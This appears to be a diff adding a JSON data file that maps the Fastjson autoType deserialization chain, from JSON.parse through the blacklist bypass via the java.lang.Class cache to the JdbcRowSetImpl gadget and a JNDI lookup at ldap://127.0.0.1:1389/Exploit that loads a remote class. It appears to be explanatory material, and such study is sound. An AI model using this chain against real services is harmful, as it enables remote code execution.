@@ -1,0 +1,146 @@
+{
+  "entry": "JSON.parse",
+  "sink": "JNDI Lookup -> Remote class loading",
+  "nodes": [
+    {
+      "id": "n1",
+      "layer": 0,
+      "type": "entry",
+      "title": "HTTP request fields enter parse",
+      "className": "com.alibaba.fastjson.JSON",
+      "method": "parseObject",
+      "desc": "The business code hands the user-controllable JSON request body to Fastjson. This step itself is harmless, but the controllable input is where the vulnerability starts.",
+      "params": [
+        {
+          "name": "text",
+          "value": "HTTP request body",
+          "desc": "User controllable, including @type can trigger autoType parsing"
+        },
+        {
+          "name": "@type",
+          "value": "payload field",
+          "desc": "Target class name, determines which class to instantiate"
+        }
+      ],
+      "code": "// Entry: The business code hands the request body to Fastjson\npublic static Object parseObject(String text) {\n    return JSON.parse(text);\n}\n// text is the HTTP request body (user controllable)\nString text = request.getBody();\nObject o = JSON.parse(text); // ← Enter analysis",
+      "next": [
+        "n2"
+      ]
+    },
+    {
+      "id": "n2",
+      "layer": 1,
+      "type": "parser",
+      "title": "DefaultJSONParser recognizes @type",
+      "className": "com.alibaba.fastjson.parser.DefaultJSONParser",
+      "method": "parseObject",
+      "desc": "The parser reads the field name, records the target class name when encountering @type, and enters the class loading and instantiation process.",
+      "params": [
+        {
+          "name": "typeName",
+          "value": "The value of @type in JSON",
+          "desc": "Attacker controllable class name"
+        }
+      ],
+      "code": "// DefaultJSONParser parsing object\nif (key == JSON.DEFAULT_TYPE_KEY) {\n    String typeName = lexer.stringVal();\n    // Determine the loading class based on typeName\n}",
+      "next": [
+        "n3"
+      ]
+    },
+    {
+      "id": "n3",
+      "layer": 2,
+      "type": "check",
+      "title": "checkAutoType check",
+      "className": "com.alibaba.fastjson.parser.ParserConfig",
+      "method": "checkAutoType",
+      "desc": "Determine release/rejection based on version policy. 1.2.25+ introduces a blacklist; however, java.lang.Class can write the target class into the mappings cache, and skip the blacklist when subsequent cache hits.",
+      "params": [
+        {
+          "name": "typeName",
+          "value": "Target class name",
+          "desc": "Such as com.sun.rowset.JdbcRowSetImpl"
+        },
+        {
+          "name": "expectClass",
+          "value": "expected type",
+          "desc": "Decide whether to verify by field type"
+        }
+      ],
+      "code": "public Class<?> checkAutoType(String typeName, Class<?> expectClass, int features) {\n    if (typeName == null) return null;\n    // 1.2.25+ blacklist verification\n    if (autoTypeSupport) { /* allowed */ }\n    else { /* denyList check */ }\n    // Cache hits can be returned directly\n}",
+      "versionNotes": {
+        "<=1.2.24": "autoType is allowed by default, no need to bypass",
+        "1.2.25-1.2.47": "The blacklist can be bypassed using the java.lang.Class cache",
+        ">=1.2.48": "safeMode and stricter validation, limited use"
+      },
+      "next": [
+        "n4"
+      ]
+    },
+    {
+      "id": "n4",
+      "layer": 3,
+      "type": "gadget",
+      "title": "Instantiate JdbcRowSetImpl and assign value",
+      "className": "com.sun.rowset.JdbcRowSetImpl",
+      "method": "setAutoCommit",
+      "desc": "Load JdbcRowSetImpl after cache bypass; connect() is triggered when autoCommit=true is set.",
+      "params": [
+        {
+          "name": "dataSourceName",
+          "value": "ldap://127.0.0.1:1389/Exploit",
+          "desc": "JNDI service address"
+        },
+        {
+          "name": "autoCommit",
+          "value": "true",
+          "desc": "Trigger connection and lookup"
+        }
+      ],
+      "code": "public void setAutoCommit(boolean autoCommit) throws SQLException {\n    // trigger connection\n    connect();\n    // ...\n}\n\nprivate void connect() throws SQLException {\n    // Use dataSourceName to do JNDI queries\n}",
+      "next": [
+        "n5"
+      ]
+    },
+    {
+      "id": "n5",
+      "layer": 5,
+      "type": "sink",
+      "title": "JNDI Lookup -> Remote class loading",
+      "className": "javax.naming.InitialContext",
+      "method": "lookup",
+      "desc": "Finally, JNDI lookup is called to obtain remote objects/classes from LDAP/RMI to complete code execution.",
+      "params": [
+        {
+          "name": "name",
+          "value": "dataSourceName",
+          "desc": "LDAP/RMI address"
+        }
+      ],
+      "code": "InitialContext ctx = new InitialContext();\nObject obj = ctx.lookup(dataSourceName);\n// Remote codebase loads classes and instantiates them",
+      "next": []
+    }
+  ],
+  "edges": [
+    {
+      "from": "n1",
+      "to": "n2",
+      "label": "@type"
+    },
+    {
+      "from": "n2",
+      "to": "n3",
+      "label": "check"
+    },
+    {
+      "from": "n3",
+      "to": "n4",
+      "label": "Release/Caching"
+    },
+    {
+      "from": "n4",
+      "to": "n5",
+      "label": "connect/lookup"
+    }
+  ]
+}
